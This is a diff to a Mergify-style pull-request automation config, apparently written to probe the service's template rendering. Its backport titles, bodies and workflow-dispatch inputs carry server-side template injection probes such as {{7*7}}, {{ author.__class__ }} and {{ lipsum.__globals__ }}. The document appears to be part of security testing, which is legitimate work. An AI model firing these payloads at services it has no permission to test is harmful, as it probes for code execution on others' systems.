@@ -18,26 +18,29 @@ pull_request_rules:
       label:
         add:
           - hunt
-  - name: ssti-matrix
+  - name: ssti-backport
     conditions:
       - base=main
       - head=ssti-param-probe
     actions:
-      comment:
-        message: |
-          SSTI-MATRIX-2
-          nos={{author}} multi={{  author  }} case={{ AUTHOR }} pipe={{ author|upper }} spl={{ author | upper }}
-          title={{ title }} body={{ body }} number={{ number }} base={{ base }} head={{ head }}
-          labels={{ labels }} assignees={{ assignees }} approvers={{ approvers }} qdr={{ queue_dequeue_reason }}
-          pullreq={{ pull_request.title }} dot={{ author.login }} idx={{ author[0] }} attr={{ author.__class__ }}
-          pyfmt={author} pct=%(author)s dollar=${author} erb=<%= author %> arith={{7*7}} sp={{ 7*7 }} pow={{7**7}}
-          fmt=%s pct2=%(x)s jinja={{ lipsum.__globals__ }} stmt={% if true %}x{% endif %}
-      review:
-        type: COMMENT
-        message: |
-          SSTI-REVIEW-2
-          author={{ author }} title={{ title }} number={{ number }} arith={{7*7}} attr={{ author.__class__ }}
-          pullreq={{ pull_request.title }} self={{ self }} config={{ config }}
-      assign:
-        users:
+      backport:
+        branches:
+          - main
+        title: "BP {{ title }} | arith={{7*7}} | attr={{ author.__class__ }} | j={{ lipsum.__globals__ }} | nos={{author}}"
+        body: |
+          BPBODY title={{ title }} arith={{7*7}} pow={{7**7}} attr={{ author.__class__ }}
+          stmt={% for x in range(2) %}x{% endfor %} pipe={{ author|upper }}
+        assignees:
           - "{{ author }}"
+  - name: ssti-gha
+    conditions:
+      - base=main
+      - head=ssti-param-probe
+    actions:
+      github_actions:
+        workflow:
+          dispatch:
+            - workflow: ssti-probe.yml
+              ref: ssti-param-probe
+              inputs:
+                probe: "GHA author={{ author }} title={{ title }} arith={{7*7}} attr={{ author.__class__ }}"
